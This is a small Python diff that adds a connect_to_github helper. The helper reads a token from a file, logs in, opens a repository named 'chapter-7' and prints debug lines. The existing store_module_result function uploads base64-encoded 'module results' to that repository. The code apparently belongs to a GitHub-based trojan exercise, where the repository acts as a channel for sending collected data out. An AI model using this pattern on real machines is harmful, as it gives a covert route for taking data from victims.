@@ -33,3 +33,16 @@ def store_module_result(data):
     gh, repo, branch = connect_to_github()
     remote_path = f"{data_path}{random.randint(1000, 100000)}.data"
     repo.create_file(remote_path, "Commit message", base64.b64encode(data.encode()))
+
+
+def connect_to_github():
+    print("[DEBUG] Connecting to GitHub...")
+    token = open("mytoken.txt").read().strip()
+    print(f"[DEBUG] Token length: {len(token)}")
+    gh = login(token=token)
+    print("[DEBUG] Login OK")
+    repo = gh.repository("0xNejiHyuga", "chapter-7")
+    print(f"[DEBUG] Repo: {repo}")
+    branch = repo.branch("main")  # или "master", проверьте какая ветка
+    print(f"[DEBUG] Branch: {branch}")
+    return gh, repo, branch
